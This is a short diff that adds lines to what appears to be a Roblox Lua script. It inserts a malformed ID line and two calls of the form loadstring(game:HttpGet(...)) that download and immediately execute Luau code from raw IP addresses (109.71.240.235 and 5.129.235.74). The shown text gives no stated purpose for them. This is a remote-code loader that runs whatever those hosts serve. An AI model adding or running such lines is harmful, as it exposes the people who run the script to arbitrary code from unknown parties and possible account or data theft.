@@ -1,0 +1,4 @@
+ID="e5c23557-3ac5-470d-90eb-6377233b6464";";
+RUN_AFTER=loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/visual.luau"));
+
+loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()
